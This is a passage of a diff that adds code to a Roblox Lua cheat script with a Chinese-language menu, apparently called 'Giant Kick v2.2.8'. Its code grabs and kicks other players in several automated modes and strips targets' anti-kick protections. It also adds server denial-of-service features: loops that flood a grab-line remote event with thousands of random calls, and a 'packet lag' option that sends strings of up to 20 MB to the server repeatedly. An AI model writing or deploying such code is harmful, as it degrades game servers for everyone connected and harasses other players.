+
+                        if tRoot and SavedPos and (tRoot.Position - SavedPos.Position).Magnitude > 25 then
+                            hasReachedHome = false
+                            GKLib.GrabTargetAtPos(blobRoot, target, CG, GE, R_Det, function() return backDriftEnabled and autoSitEnabled end, SavedPos)
+                            hasReachedHome = true
+                        else
+                            hasReachedHome = true
+                        end
+
+                        if GKLib.IsTargetValid(target) and selectedTargetPlayer == target and SavedPos then
+                            local centerTargetCF = SavedPos * CFrame.new(0, 15, -2)
+                            if not hasReachedHome then
+                                GKLib.ApplyCFrame(blobRoot, SavedPos)
+                            else
+                                local centerPos = SavedPos.Position + Vector3.new(0, 18, 0)
+                                backDriftAngle = (backDriftAngle + (dt * orbitSpeed2 * 1.0)) % (math.pi * 2)
+                                local offset = Vector3.new(math.cos(backDriftAngle) * orbitRadius, 0, math.sin(backDriftAngle) * orbitRadius)
+                                local giantPos = centerPos + offset
+                                local giantCF = CFrame.lookAt(giantPos, giantPos + (giantPos - centerPos))
+                                GKLib.ApplyCFrame(blobRoot, giantCF)
+                            end
+
+                            if tick() - packetTimer > 0.02 then
+                                packetTimer = tick()
+                                GKLib.ProcessSingleTargetKick(GE, CG, CD, R_Det, target, centerTargetCF, true)
+                            end
+                        elseif blobRoot and SavedPos then
+                            GKLib.ApplyCFrame(blobRoot, SavedPos)
+                        end
+                    end
+                end
+            end
+            backDriftAngle = 0
+            GKLib.resetHands()
+        end)
+    end
+
+    -- 雙踢模式
+    local dualKickEnabled, dualKickThread = false, nil
+    local function toggleDualKick(on)
+        if dualKickThread then task.cancel(dualKickThread) dualKickThread = nil end
+        dualKickEnabled = on
+        if not on then
+            GKLib.resetHands()
+            return
+        end
+
+        dualKickThread = task.spawn(function()
+            local packetTimer = 0
+            local SavedPos = nil
+            local hasFetchedBoth = false
+            local prevLeft, prevRight = nil, nil
+
+            while dualKickEnabled and autoSitEnabled do
+                local blob, blobRoot, CG, CD, GE = GKLib.EnsureReadyForKick()
+                if not blob or not blobRoot then
+                    task.wait(0.5)
+                else
+                    local leftTarget = selectedLeftTarget
+                    local rightTarget = selectedRightTarget
+
+                    if prevLeft and prevLeft ~= leftTarget and prevLeft ~= rightTarget then
+                        GKLib.FreezeTargetAction(prevLeft, false)
+                    end
+                    if prevRight and prevRight ~= rightTarget and prevRight ~= leftTarget then
+                        GKLib.FreezeTargetAction(prevRight, false)
+                    end
+                    prevLeft = leftTarget
+                    prevRight = rightTarget
+
+                    if not GKLib.IsTargetValid(leftTarget) and not GKLib.IsTargetValid(rightTarget) then
+                        GKLib.UnfreezeAllTargets()
+                        SavedPos = nil
+                        hasFetchedBoth = false
+                        task.wait(0.2)
+                    else
+                        if GKLib.IsTargetValid(leftTarget) then GKLib.FreezeTargetAction(leftTarget, true) end
+                        if GKLib.IsTargetValid(rightTarget) then GKLib.FreezeTargetAction(rightTarget, true) end
+
+                        if not SavedPos then
+                            SavedPos = blobRoot.CFrame
+                            hasFetchedBoth = false
+                        end
+
+                        local R_Det = blob:FindFirstChild("RightDetector")
+                        local L_Det = blob:FindFirstChild("LeftDetector")
+
+                        local leftRoot = GKLib.IsTargetValid(leftTarget) and leftTarget.Character:FindFirstChild("HumanoidRootPart")
+                        local rightRoot = GKLib.IsTargetValid(rightTarget) and rightTarget.Character:FindFirstChild("HumanoidRootPart")
+
+                        if not hasFetchedBoth or (leftRoot and (leftRoot.Position - SavedPos.Position).Magnitude > 20) or (rightRoot and (rightRoot.Position - SavedPos.Position).Magnitude > 20) then
+                            hasFetchedBoth = false
+                            if GKLib.IsTargetValid(leftTarget) then
+                                GKLib.GrabTargetAtPos(blobRoot, leftTarget, CG, GE, L_Det, function() return dualKickEnabled and autoSitEnabled end, SavedPos)
+                            end
+                            if GKLib.IsTargetValid(rightTarget) then
+                                GKLib.GrabTargetAtPos(blobRoot, rightTarget, CG, GE, R_Det, function() return dualKickEnabled and autoSitEnabled end, SavedPos)
+                            end
+                            if blobRoot and SavedPos then
+                                GKLib.ReturnBlobToSavedPos(blobRoot, GKLib.IsTargetValid(rightTarget) and rightTarget or leftTarget, CG, GE, R_Det, SavedPos, function()
+                                    return dualKickEnabled and autoSitEnabled
+                                end)
+                            end
+                            hasFetchedBoth = true
+                            task.wait(0.05)
+                        end
+
+                        if blobRoot and SavedPos then GKLib.ApplyCFrame(blobRoot, SavedPos) end
+
+                        local leftCF = SavedPos * CFrame.new(-6, 18, -3)
+                        local rightCF = SavedPos * CFrame.new(6, 18, -3)
+
+                        if tick() - packetTimer > 0.015 then
+                            packetTimer = tick()
+                            GKLib.ProcessSingleTargetKick(GE, CG, CD, L_Det, leftTarget, leftCF, true)
+                            GKLib.ProcessSingleTargetKick(GE, CG, CD, R_Det, rightTarget, rightCF, true)
+                        end
+                        RunService.Heartbeat:Wait()
+                    end
+                end
+            end
+            GKLib.resetHands()
+        end)
+    end
+
+    -- 切換觸發器
+    triggerActiveMode = function(on)
+        toggleV1Kick(false) toggle67Kick(false) toggleUpDownKick(false) toggleAdvUpKick(false) toggleSlantKick(false) toggleDriftKick(false) toggle360CircleKick(false) toggleBackDriftKick(false) toggleDualKick(false)
+        if not on or not autoSitEnabled then
+            GKLib.resetHands()
+            return
+        end
+        if selectedKickMode == "巨人踢 v1" then toggleV1Kick(true)
+        elseif selectedKickMode == "67踢" then toggle67Kick(true)
+        elseif selectedKickMode == "上下踢" then toggleUpDownKick(true)
+        elseif selectedKickMode == "上下踢（進階版）" then toggleAdvUpKick(true)
+        elseif selectedKickMode == "斜踢" then toggleSlantKick(true)
+        elseif selectedKickMode == "甩尾踢" then toggleDriftKick(true)
+        elseif selectedKickMode == "360度踢" then toggle360CircleKick(true)
+        elseif selectedKickMode == "背甩踢" then toggleBackDriftKick(true)
+        elseif selectedKickMode == "雙踢模式" then toggleDualKick(true) end
+    end
+
+    -- ==========================================
+    -- 5. 高級控制與開關 UI
+    -- ==========================================
+    KickTab:AddSection({Name = "--- [ 防搶與高級控制 ] ---"})
+    KickTab:AddToggle({
+        Name = "🛡️ 刪除目標防踢 (SprayCanWD CFrame 精準定位擺頭)", Default = false,
+        Callback = function(on) toggleSprayCanAntiKick(on) end
+    })
+    KickTab:AddToggle({
+        Name = "🧹 移除目標防踢 (搶奪 SoundPart 並移至高空)", Default = false,
+        Callback = function(on) toggleRemoveAntiKick(on) end
+    })
+
+    -- ==========================================
+    -- 6. XOCU Lag 與 Line Lag (含強度拉桿與關閉自動清理) 區塊
+    -- ==========================================
+    KickTab:AddSection({Name = "--- [ 伺服器線卡頓與防 Lag 控制 ] ---"})
+
+    -- 清理 GrabLine 的獨立輔助函數 (遠端事件回收)
+    local function purgeAllGrabLines()
+        pcall(function()
+            local GE = ReplicatedStorage:FindFirstChild("GrabEvents")
+            local destroyRemote = GE and GE:FindFirstChild("DestroyGrabLine")
+            if destroyRemote then
+                for _, plr in ipairs(Players:GetPlayers()) do
+                    if plr.Character and plr.Character:FindFirstChild("HumanoidRootPart") then
+                        destroyRemote:FireServer(plr.Character.HumanoidRootPart)
+                    end
+                end
+                if LocalPlayer.Character and LocalPlayer.Character:FindFirstChild("HumanoidRootPart") then
+                    destroyRemote:FireServer(LocalPlayer.Character.HumanoidRootPart)
+                end
+            end
+        end)
+    end
+
+    -- 1. XOCU Lag (關閉時自動清理)
+    _G.MonsterLagEnabled = false
+    local monsterLagThread = nil
+
+    KickTab:AddToggle({
+        Name = "<font color='#8B0000'><b>🔥 XOCU Lag (伺服器負載攻擊)</b></font>",
+        Default = false,
+        Callback = function(Value)
+            _G.MonsterLagEnabled = Value
+            if monsterLagThread then
+                task.cancel(monsterLagThread)
+                monsterLagThread = nil
+            end
+
+            if Value then
+                monsterLagThread = task.spawn(function()
+                    local RepS = ReplicatedStorage
+                    local WS = Workspace
+                    local LP = LocalPlayer
+                    local GrabEvents = RepS:FindFirstChild("GrabEvents")
+                    local CreateLine = GrabEvents and GrabEvents:FindFirstChild("CreateGrabLine")
+
+                    while _G.MonsterLagEnabled and CreateLine do
+                        local spawnLocation = WS:FindFirstChild("SpawnLocation")
+                            or WS:FindFirstChild("Spawn")
+                            or (LP.Character and LP.Character:FindFirstChild("HumanoidRootPart"))
+
+                        if spawnLocation then
+                            local randomX = math.random(-9e9, 9e9)
+                            local randomZ = math.random(-9e9, 9e9)
+                            pcall(function()
+                                CreateLine:FireServer(spawnLocation, CFrame.new(randomX, 0, randomZ))
+                            end)
+                        end
+                        task.wait()
+                    end
+                end)
+            else
+                purgeAllGrabLines()
+            end
+        end
+    })
+
+    -- 2. Line Lag (含可調強度拉桿，關閉時自動清理)
+    local lineLagActive = false
+    local lineLagTask = nil
+    local lineLagMultiplier = 5
+
+    KickTab:AddSlider({
+        Name = "⚡ Line Lag 強度 (倍率 1-50)",
+        Min = 1,
+        Max = 50,
+        Default = 5,
+        Increment = 1,
+        ValueName = "倍",
+        Callback = function(v)
+            lineLagMultiplier = v
+        end
+    })
+
+    KickTab:AddToggle({
+        Name = "Line Lag",
+        Default = false,
+        Callback = function(v)
+            lineLagActive = v
+            if lineLagTask then
+                task.cancel(lineLagTask)
+                lineLagTask = nil
+            end
+            if v then
+                lineLagTask = task.spawn(function()
+                    local GrabEvents = ReplicatedStorage:FindFirstChild("GrabEvents")
+                    local CreateGrabLine = GrabEvents and GrabEvents:FindFirstChild("CreateGrabLine")
+
+                    while lineLagActive and CreateGrabLine do
+                        local SpawnLocation = Workspace:FindFirstChild("SpawnLocation")
+                            or Workspace:FindFirstChild("Spawn")
+                            or (LocalPlayer.Character and LocalPlayer.Character:FindFirstChild("HumanoidRootPart"))
+
+                        if SpawnLocation then
+                            local sendAmount = 20 * lineLagMultiplier
+                            for _ = 1, sendAmount do
+                                if not lineLagActive then break end
+                                local randomX = math.random(-1000000000, 1000000000)
+                                local randomZ = math.random(-1000000000, 1000000000)
+
+                                pcall(function()
+                                    CreateGrabLine:FireServer(SpawnLocation, CFrame.new(randomX, 0, randomZ))
+                                end)
+                            end
+                        end
+
+                        task.wait(0.02)
+                    end
+                end)
+            else
+                purgeAllGrabLines()
+            end
+        end
+    })
+
+    local antiLagCleanupThread = nil
+    local antiLagCleanupEnabled = false
+
+    KickTab:AddToggle({
+        Name = "🛡️ 防 Lag 刪除 (開闢獨立線路清理 GrabLine)",
+        Default = false,
+        Callback = function(state)
+            antiLagCleanupEnabled = state
+            if antiLagCleanupThread then
+                task.cancel(antiLagCleanupThread)
+                antiLagCleanupThread = nil
+            end
+
+            if state then
+                antiLagCleanupThread = task.spawn(function()
+                    while antiLagCleanupEnabled do
+                        if not _G.MonsterLagEnabled and not lineLagActive then
+                            purgeAllGrabLines()
+                        end
+                        task.wait(0.1)
+                    end
+                end)
+            else
+                purgeAllGrabLines()
+            end
+        end
+    })
+
+    -- ==========================================
+    -- 7. 包裹卡頓 (Packet Lag) 獨立區塊
+    -- ==========================================
+    KickTab:AddSection({Name = "--- [ 包裹卡頓 (Packet Lag) 控制 ] ---"})
+
+    local packetLagActive = false
+    local packetLagTask = nil
+    local packetLagSize = 1
+
+    local function getPacketSize()
+        return packetLagSize * 1000000
+    end
+
+    KickTab:AddSlider({
+        Name = "📦 Packet Size (MB)",
+        Min = 1,
+        Max = 20,
+        Default = 1,
+        Increment = 1,
+        ValueName = "MB",
+        Callback = function(v)
+            packetLagSize = v
+        end
+    })
+
+    KickTab:AddButton({
+        Name = "📦 發送包裹卡頓 (單次)",
+        Callback = function()
+            local GrabEvents = ReplicatedStorage:FindFirstChild("GrabEvents")
+            local ExtendGrabLine = GrabEvents and GrabEvents:FindFirstChild("ExtendGrabLine")
+            if not ExtendGrabLine then return end
+            local size = getPacketSize()
+            pcall(function()
+                ExtendGrabLine:FireServer(string.rep("A", size))
+            end)
+        end
+    })
+
+    KickTab:AddToggle({
+        Name = "📦 包裹卡頓 (迴圈循環)",
+        Default = false,
+        Callback = function(Value)
+            packetLagActive = Value
+            if packetLagTask then
+                task.cancel(packetLagTask)
+                packetLagTask = nil
+            end
+
+            if Value then
+                packetLagTask = task.spawn(function()
+                    local GrabEvents = ReplicatedStorage:FindFirstChild("GrabEvents")
+                    local ExtendGrabLine = GrabEvents and GrabEvents:FindFirstChild("ExtendGrabLine")
+                    if not ExtendGrabLine then
+                        packetLagActive = false
+                        return
+                    end
+                    local size = getPacketSize()
+                    while packetLagActive do
+                        task.wait(0.5)
+                        pcall(function()
+                            ExtendGrabLine:FireServer(string.rep("A", size))
+                        end)
+                    end
+                end)
+            else
+                pcall(function()
+                    local GrabEvents = ReplicatedStorage:FindFirstChild("GrabEvents")
+                    local ExtendGrabLine = GrabEvents and GrabEvents:FindFirstChild("ExtendGrabLine")
+                    if ExtendGrabLine then
+                        ExtendGrabLine:FireServer("")
+                    end
+                end)
+            end
+        end
+    })
+
+    KickTab:AddSection({Name = "--- [ 各模式獨立開關控制 ] ---"})
+    KickTab:AddToggle({Name = "開啟 巨人踢 v1", Default = false, Callback = function(on) if autoSitEnabled then toggleV1Kick(on) else toggleV1Kick(false) end end})
+    KickTab:AddToggle({Name = "開啟 67踢", Default = false, Callback = function(on) if autoSitEnabled then toggle67Kick(on) else toggle67Kick(false) end end})
+    KickTab:AddToggle({Name = "開啟 上下踢", Default = false, Callback = function(on) if autoSitEnabled then toggleUpDownKick(on) else toggleUpDownKick(false) end end})
+    KickTab:AddToggle({Name = "開啟 上下踢（進階版）", Default = false, Callback = function(on) if autoSitEnabled then toggleAdvUpKick(on) else toggleAdvUpKick(false) end end})
+    KickTab:AddToggle({Name = "開啟 斜踢", Default = false, Callback = function(on) if autoSitEnabled then toggleSlantKick(on) else toggleSlantKick(false) end end})
+    KickTab:AddToggle({Name = "開啟 甩尾踢", Default = false, Callback = function(on) if autoSitEnabled then toggleDriftKick(on) else toggleDriftKick(false) end end})
+    KickTab:AddToggle({Name = "開啟 360度踢", Default = false, Callback = function(on) if autoSitEnabled then toggle360CircleKick(on) else toggle360CircleKick(false) end end})
+    KickTab:AddToggle({Name = "開啟 背甩踢", Default = false, Callback = function(on) if autoSitEnabled then toggleBackDriftKick(on) else toggleBackDriftKick(false) end end})
+    KickTab:AddToggle({Name = "開啟 雙踢模式", Default = false, Callback = function(on) if autoSitEnabled then toggleDualKick(on) else toggleDualKick(false) end end})
+
+end)
+-- =========== 巨人踢 v2.2.8 結束 ===========
